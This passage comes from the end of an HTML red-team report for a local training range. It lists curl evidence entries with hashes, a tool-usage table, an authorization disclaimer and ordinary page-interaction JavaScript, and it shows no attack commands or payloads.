+<dl class="meta-grid"><div class="mono"><dt>ID</dt><dd>ev_mwyzeqe4_m9ok1l39c6</dd></div><div><dt>Target</dt><dd>http://192.168.100.101:8081/ping</dd></div><div><dt>Collected</dt><dd>2026-11-27 12:52Z</dd></div><div><dt>Bytes</dt><dd>333 B</dd></div><div><dt>Linked findings</dt><dd>&lt;a href=&quot;#finding-nd_mwyzeqe3zchsne&quot;&gt;nd_mwyzeqe3zchsne&lt;/a&gt;, &lt;a href=&quot;#finding-nd_mwyze8zm0faaxk&quot;&gt;nd_mwyze8zm0faaxk&lt;/a&gt;</dd></div><div class="mono"><dt>File</dt><dd>curl-on-http-192-168-100-101-8081-ping-exit-0.txt</dd></div></dl>
+<div class="hash-row"><span class="hash-label">SHA-256</span><code class="hash">8f4f3dc60872fe28894c472053db2bf40930aa2257d428c0dab5673346ac9c27</code><button type="button" class="copy no-print" data-copy="8f4f3dc60872fe28894c472053db2bf40930aa2257d428c0dab5673346ac9c27">Copy hash</button></div>
+
+</article>
+<article class="evidence-card" data-evidence-id="ev_mwyze1c2_e1j2e6cnd3" id="evidence-ev_mwyze1c2_e1j2e6cnd3">
+<header class="evidence-head"><span class="chip">Tool output</span><h4>curl on http://192.168.100.101:8081/ (exit 0)</h4></header>
+<dl class="meta-grid"><div class="mono"><dt>ID</dt><dd>ev_mwyze1c2_e1j2e6cnd3</dd></div><div><dt>Target</dt><dd>http://192.168.100.101:8081/</dd></div><div><dt>Collected</dt><dd>2026-11-27 12:52Z</dd></div><div><dt>Bytes</dt><dd>514 B</dd></div><div><dt>Linked findings</dt><dd>&lt;a href=&quot;#finding-nd_mwyze1c1tsy6sr&quot;&gt;nd_mwyze1c1tsy6sr&lt;/a&gt;</dd></div><div class="mono"><dt>File</dt><dd>curl-on-http-192-168-100-101-8081-exit-0.txt</dd></div></dl>
+<div class="hash-row"><span class="hash-label">SHA-256</span><code class="hash">4a71175663546869143bf7a4a7796da46d7575f7146942d0b31143db5885908a</code><button type="button" class="copy no-print" data-copy="4a71175663546869143bf7a4a7796da46d7575f7146942d0b31143db5885908a">Copy hash</button></div>
+
+</article>
+<article class="evidence-card" data-evidence-id="ev_mwyzdidl_3sfs8voo83" id="evidence-ev_mwyzdidl_3sfs8voo83">
+<header class="evidence-head"><span class="chip">Tool output</span><h4>curl on http://192.168.100.101:8081/ping (exit 0)</h4></header>
+<dl class="meta-grid"><div class="mono"><dt>ID</dt><dd>ev_mwyzdidl_3sfs8voo83</dd></div><div><dt>Target</dt><dd>http://192.168.100.101:8081/ping</dd></div><div><dt>Collected</dt><dd>2026-11-27 12:51Z</dd></div><div><dt>Bytes</dt><dd>291 B</dd></div><div><dt>Linked findings</dt><dd>&lt;a href=&quot;#finding-nd_mwyzdidljebkdf&quot;&gt;nd_mwyzdidljebkdf&lt;/a&gt;, &lt;a href=&quot;#finding-nd_mwyze8zm0faaxk&quot;&gt;nd_mwyze8zm0faaxk&lt;/a&gt;</dd></div><div class="mono"><dt>File</dt><dd>curl-on-http-192-168-100-101-8081-ping-exit-0.txt</dd></div></dl>
+<div class="hash-row"><span class="hash-label">SHA-256</span><code class="hash">8c46fa58f7a60296ce03f129523dd82908225d1a9b107e48441588e9228be910</code><button type="button" class="copy no-print" data-copy="8c46fa58f7a60296ce03f129523dd82908225d1a9b107e48441588e9228be910">Copy hash</button></div>
+
+</article>
+<article class="evidence-card" data-evidence-id="ev_mwyzdael_440vwsirpg" id="evidence-ev_mwyzdael_440vwsirpg">
+<header class="evidence-head"><span class="chip">Tool output</span><h4>curl on http://192.168.100.101:8081/ (exit 0)</h4></header>
+<dl class="meta-grid"><div class="mono"><dt>ID</dt><dd>ev_mwyzdael_440vwsirpg</dd></div><div><dt>Target</dt><dd>http://192.168.100.101:8081/</dd></div><div><dt>Collected</dt><dd>2026-11-27 12:51Z</dd></div><div><dt>Bytes</dt><dd>668 B</dd></div><div><dt>Linked findings</dt><dd>&lt;a href=&quot;#finding-nd_mwyzdaek3hd9sv&quot;&gt;nd_mwyzdaek3hd9sv&lt;/a&gt;</dd></div><div class="mono"><dt>File</dt><dd>curl-on-http-192-168-100-101-8081-exit-0.txt</dd></div></dl>
+<div class="hash-row"><span class="hash-label">SHA-256</span><code class="hash">14b22ccca6dc5df9e8483d192f01098547c66aa9db7d732a585037c91bc884f6</code><button type="button" class="copy no-print" data-copy="14b22ccca6dc5df9e8483d192f01098547c66aa9db7d732a585037c91bc884f6">Copy hash</button></div>
+
+</article>
+</div>
+<h3>Captured data (1)</h3><div class="evidence-grid">
+<article class="evidence-card" data-evidence-id="ev_mwyzd2gu_lx0t4snwej" id="evidence-ev_mwyzd2gu_lx0t4snwej">
+<header class="evidence-head"><span class="chip">JSON data</span><h4>Web assessment http://192.168.100.101:8081/</h4></header>
+<dl class="meta-grid"><div class="mono"><dt>ID</dt><dd>ev_mwyzd2gu_lx0t4snwej</dd></div><div><dt>Target</dt><dd>http://192.168.100.101:8081/</dd></div><div><dt>Collected</dt><dd>2026-11-27 12:51Z</dd></div><div><dt>Bytes</dt><dd>4.9 KB</dd></div><div><dt>Linked findings</dt><dd>None</dd></div><div class="mono"><dt>File</dt><dd>web-assessment-http-192-168-100-101-8081.json</dd></div></dl>
+<div class="hash-row"><span class="hash-label">SHA-256</span><code class="hash">b9e3d702ab5200bd837ecb3048e8eac1c282479b26b42dfe579491f297903a62</code><button type="button" class="copy no-print" data-copy="b9e3d702ab5200bd837ecb3048e8eac1c282479b26b42dfe579491f297903a62">Copy hash</button></div>
+
+</article>
+</div>
+</section>
+<section id="tools" class="report-section major">
+<h2>Appendix — Tool inventory</h2>
+<p>Tools recorded in the engagement store. Counts come from recorded tool runs; command lines and process details are deliberately omitted from the client report.</p><div class="table-wrap" role="region" aria-label="Appendix — Tool inventory" tabindex="0"><table class="data-table tools-table"><caption>Appendix — Tool inventory</caption><thead><tr><th scope="col">Tool</th><th scope="col">Runs</th><th scope="col">Non-zero exits</th><th scope="col">Phases</th><th scope="col">First recorded use</th><th scope="col">Last recorded use</th></tr></thead><tbody><tr><td data-label="Tool">curl</td><td data-label="Runs">8</td><td data-label="Non-zero exits">0</td><td data-label="Phases">Enumeration, Exploitation, Lateral movement, Post-exploitation, Privilege escalation, Reconnaissance, Vulnerability analysis</td><td data-label="First recorded use">2026-11-27 12:51Z</td><td data-label="Last recorded use">2026-11-27 12:53Z</td></tr><tr><td data-label="Tool">nuclei</td><td data-label="Runs">1</td><td data-label="Non-zero exits">0</td><td data-label="Phases">Vulnerability analysis</td><td data-label="First recorded use">2026-11-27 13:29Z</td><td data-label="Last recorded use">2026-11-27 13:29Z</td></tr></tbody></table></div>
+</section>
+<section id="disclaimer" class="report-section major">
+<h2>Authorization Disclaimer</h2>
+<div class="disclaimer"><p>This report was produced by DSH Red Team for engagement RT-20261127-F11C for Local training range. It is confidential and intended only for authorized recipients. Testing was performed exclusively against targets explicitly listed in the Rules of Engagement, and entities marked as exclusions were not tested. Findings reflect the state of the environment at the time of testing; issues introduced or disclosed later may not be covered. The report is provided as-is without warranty of any kind. All testing required written authorization, and any use of these results outside the agreed scope is the responsibility of the recipient.</p><p><strong>Distribution is limited to the engagement client and authorized recipients. Do not reuse this report as authorization for additional testing.</strong></p></div>
+</section>
+</main>
+<footer class="report-footer">
+<p><strong>RT-20261127-F11C</strong> · CONFIDENTIAL · [DISTRIBUTION]</p>
+<p>Generated by DSH Red Team · 2026-11-27 15:09Z · Report version [REPORT VERSION] · Report format version 1.0.0</p>
+<p class="report-pages">Page <span data-page-current>1</span> of <span data-page-total>1</span></p>
+</footer>
+</div>
+<div class="print-footer" aria-hidden="true"><span>RT-20261127-F11C · Report ID: [REPORT ID]</span><span class="page-of"></span></div>
+<script>
+(function () {
+  var root = document.documentElement;
+  try {
+    var saved = window.localStorage.getItem('dsh-report-theme');
+    if (saved === 'light' || saved === 'dark') root.setAttribute('data-theme', saved);
+  } catch (error) {}
+  var toggle = document.getElementById('theme-toggle');
+  if (toggle) toggle.addEventListener('click', function () {
+    var dark = root.getAttribute('data-theme') === 'dark' ||
+      (!root.getAttribute('data-theme') && window.matchMedia && window.matchMedia('(prefers-color-scheme: dark)').matches);
+    var next = dark ? 'light' : 'dark';
+    root.setAttribute('data-theme', next);
+    try { window.localStorage.setItem('dsh-report-theme', next); } catch (error) {}
+  });
+  var printButton = document.getElementById('print-report');
+  if (printButton) printButton.addEventListener('click', function () { window.print(); });
+  var toc = document.querySelector('.toc-details');
+  var lastMobile = null;
+  function syncToc() {
+    if (!toc || !window.matchMedia) return;
+    var mobile = window.matchMedia('(max-width: 1023px)').matches;
+    if (mobile === lastMobile) return;
+    lastMobile = mobile;
+    toc.open = !mobile;
+  }
+  syncToc();
+  if (window.addEventListener) window.addEventListener('resize', syncToc);
+  var links = Array.prototype.slice.call(document.querySelectorAll('a[data-toc]'));
+  if ('IntersectionObserver' in window && links.length) {
+    var byId = {};
+    links.forEach(function (link) { byId[link.getAttribute('href').slice(1)] = link; });
+    var observer = new IntersectionObserver(function (entries) {
+      entries.forEach(function (entry) {
+        if (!entry.isIntersecting) return;
+        links.forEach(function (link) { link.removeAttribute('aria-current'); });
+        var active = byId[entry.target.id];
+        if (active) active.setAttribute('aria-current', 'location');
+      });
+    }, { rootMargin: '-10% 0px -75% 0px', threshold: 0 });
+    Object.keys(byId).forEach(function (id) {
+      var target = document.getElementById(id);
+      if (target) observer.observe(target);
+    });
+  }
+  Array.prototype.forEach.call(document.querySelectorAll('button[data-copy]'), function (button) {
+    button.addEventListener('click', function () {
+      var value = button.getAttribute('data-copy') || '';
+      var done = function () {
+        var previous = button.textContent;
+        button.textContent = "Copied";
+        window.setTimeout(function () { button.textContent = previous; }, 1400);
+      };
+      if (navigator.clipboard && navigator.clipboard.writeText) {
+        navigator.clipboard.writeText(value).then(done, function () {});
+      }
+    });
+  });
+  window.addEventListener('beforeprint', function () {
+    Array.prototype.forEach.call(document.querySelectorAll('img[loading="lazy"]'), function (img) {
+      img.setAttribute('loading', 'eager');
+    });
+  });
+  var pageCurrentNodes = document.querySelectorAll('[data-page-current]');
+  var pageTotalNodes = document.querySelectorAll('[data-page-total]');
+  function syncPageCounter() {
+    if (!pageCurrentNodes.length && !pageTotalNodes.length) return;
+    var viewport = Math.max(1, window.innerHeight || 800);
+    var total = Math.max(1, Math.round(document.body.scrollHeight / viewport));
+    var current = Math.min(total, Math.floor((window.scrollY || 0) / viewport) + 1);
+    Array.prototype.forEach.call(pageCurrentNodes, function (node) { node.textContent = String(current); });
+    Array.prototype.forEach.call(pageTotalNodes, function (node) { node.textContent = String(total); });
+  }
+  syncPageCounter();
+  window.addEventListener('resize', syncPageCounter);
+  window.addEventListener('scroll', syncPageCounter, { passive: true });
+})();
+</script>
+</body>
+</html>
